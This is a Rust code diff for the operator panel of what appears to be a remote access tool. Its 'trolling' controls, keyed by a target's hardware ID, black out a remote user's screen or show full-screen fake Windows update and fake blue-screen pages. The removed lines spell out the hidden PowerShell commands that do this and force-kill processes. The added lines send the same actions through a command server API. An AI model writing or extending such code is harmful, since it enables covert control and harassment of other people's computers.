@@ -239,41 +239,51 @@ pub fn Options(hwid: String) -> Element {
     });
 
     let mut toggle_overlay = {
-        let dispatch = dispatch_shell_cmd.clone();
+        let hwid = hwid.clone();
+        let auth = auth.clone();
         move |_| {
             if overlay_active() {
                 overlay_active.set(false);
                 overlay_time_left.set(0);
-                // Stop Overlay
-                let stop_cmd = "Stop-Process -Name msedge -Force; Stop-Process -Name msedge -ErrorAction SilentlyContinue; (Get-CimInstance Win32_Process -Filter \"Name = 'powershell.exe'\" -ErrorAction SilentlyContinue) | Where-Object { $_.CommandLine -like '*PresentationFramework*' } | ForEach-Object { Stop-Process -Id $_.ProcessId -Force -ErrorAction SilentlyContinue }";
-                dispatch(ShellType::Powershell, stop_cmd.to_string());
+                
+                let hwid = hwid.clone();
+                let auth = auth.clone();
+                spawn(async move {
+                    let api_url = AuthState::api_url();
+                    if let Some(c) = auth.api_client() {
+                        let req = shared::models::trolling::OverlayRequest {
+                            active: false,
+                            overlay_type: "black".to_string(),
+                            duration: 0,
+                        };
+                        let _ = c.post(format!("{}/api/clients/{}/trolling/overlay", api_url, hwid))
+                            .json(&req)
+                            .send()
+                            .await;
+                    }
+                });
             } else {
                 let duration = overlay_duration();
+                let o_type = overlay_type();
                 overlay_active.set(true);
                 overlay_time_left.set(duration);
-                // Start Overlay with auto-stop timer if duration is specified (> 0)
-                if overlay_type() == "black" {
-                    let cmd = if duration > 0 {
-                        format!("Start-Process powershell -ArgumentList \"-STA -WindowStyle Hidden -Command \\\"Add-Type -AssemblyName PresentationFramework; $w = New-Object System.Windows.Window; $w.WindowStyle = 'None'; $w.WindowState = 'Maximized'; $w.Topmost = $true; $w.Background = 'Black'; $w.Show(); Start-Sleep -Seconds {}; $w.Close()\\\"\"", duration)
-                    } else {
-                        "Start-Process powershell -ArgumentList \"-STA -WindowStyle Hidden -Command \\\"Add-Type -AssemblyName PresentationFramework; $w = New-Object System.Windows.Window; $w.WindowStyle = 'None'; $w.WindowState = 'Maximized'; $w.Topmost = $true; $w.Background = 'Black'; $w.ShowDialog()\\\"\"".to_string()
-                    };
-                    dispatch(ShellType::Powershell, cmd);
-                } else if overlay_type() == "updates" {
-                    let cmd = if duration > 0 {
-                        format!("Start-Process msedge.exe -ArgumentList \"--kiosk https://fakeupdate.net/10/index.html --edge-kiosk-type=fullscreen\"; Start-Sleep -Seconds {}; Stop-Process -Name msedge -Force", duration)
-                    } else {
-                        "Start-Process msedge.exe -ArgumentList \"--kiosk https://fakeupdate.net/10/index.html --edge-kiosk-type=fullscreen\"".to_string()
-                    };
-                    dispatch(ShellType::Powershell, cmd);
-                } else {
-                    let cmd = if duration > 0 {
-                        format!("Start-Process msedge.exe -ArgumentList \"--kiosk https://fakeupdate.net/bsod/ --edge-kiosk-type=fullscreen\"; Start-Sleep -Seconds {}; Stop-Process -Name msedge -Force", duration)
-                    } else {
-                        "Start-Process msedge.exe -ArgumentList \"--kiosk https://fakeupdate.net/bsod/ --edge-kiosk-type=fullscreen\"".to_string()
-                    };
-                    dispatch(ShellType::Powershell, cmd);
-                }
+                
+                let hwid = hwid.clone();
+                let auth = auth.clone();
+                spawn(async move {
+                    let api_url = AuthState::api_url();
+                    if let Some(c) = auth.api_client() {
+                        let req = shared::models::trolling::OverlayRequest {
+                            active: true,
+                            overlay_type: o_type,
+                            duration,
+                        };
+                        let _ = c.post(format!("{}/api/clients/{}/trolling/overlay", api_url, hwid))
+                            .json(&req)
+                            .send()
+                            .await;
+                    }
+                });
             }
         }
     };
@@ -427,7 +437,6 @@ pub fn Options(hwid: String) -> Element {
                             desktop_hidden,
                             input_locked,
                             on_toggle_overlay: move |_| toggle_overlay(()),
-                            on_dispatch_cmd: move |(shell, cmd)| dispatch_shell_cmd(shell, cmd),
                         }
                     },
                     "media" => rsx! {
